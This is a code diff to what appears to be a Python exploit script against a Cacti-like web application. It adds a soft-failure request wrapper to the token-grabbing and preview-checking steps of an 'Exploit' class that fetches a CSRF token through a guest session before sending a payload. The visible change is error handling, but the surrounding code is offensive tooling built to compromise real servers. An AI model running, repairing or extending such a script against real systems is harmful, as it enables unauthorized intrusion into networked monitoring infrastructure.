@@ -153,6 +153,12 @@ class Target:
     def get(self, path: str, **kw) -> requests.Response:
         return self.session.get(self.base + path, timeout=self.timeout, **kw)
 
+    def get_soft(self, path: str) -> requests.Response | None:
+        try:
+            return self.get(path)
+        except requests.RequestException:
+            return None
+
     def post(self, path: str, data: dict) -> requests.Response:
         return self.session.post(self.base + path, data=data, timeout=self.timeout)
 
@@ -162,14 +168,15 @@ class Target:
 
 def grab_token(t: Target) -> tuple[str | None, str]:
     """Return (token, mode). mode='user' on the per-user profile path, else 'global'."""
-    r = t.get("/auth_profile.php?tab=general&header=false")
-    body = r.text
+    r = t.get_soft("/auth_profile.php?tab=general&header=false")
+    body = r.text if r is not None else ""
     if "User Account Details" in body or "User Profile" in body:
         tok = extract_token(body)
         if tok:
             return tok, "user"
 
-    p = t.get("/graph_view.php?action=preview&page=1&clear=1").text
+    pr = t.get_soft("/graph_view.php?action=preview&page=1&clear=1")
+    p = pr.text if pr is not None else ""
     if "Preview Mode" in p:
         tok = extract_token(p)
         if tok:
@@ -264,12 +271,17 @@ class Exploit:
                 f"[dim](FILTER_VALIDATE_INT may truncate the payload)[/]"
             )
 
-        preview = self.t.get("/graph_view.php?action=preview&page=1&clear=1").text
+        pr = self.t.get_soft("/graph_view.php?action=preview&page=1&clear=1")
+        if pr is None:
+            fail("target did not answer.", "unreachable from here, or blocked.")
+            raise SystemExit(7)
+        preview = pr.text
         if "Preview Mode" not in preview:
             fail("guest session is live but the preview page does not render.", "guest lacks show_preview.")
             raise SystemExit(3)
 
-        if self.t.get("/lib/html_graph.php").status_code != 200:
+        probe = self.t.get_soft("/lib/html_graph.php")
+        if probe is not None and probe.status_code != 200:
             console.print("[warn]![/] lib/html_graph.php is not served, box may be 0.8.x")
 
         if not self.graph_id:
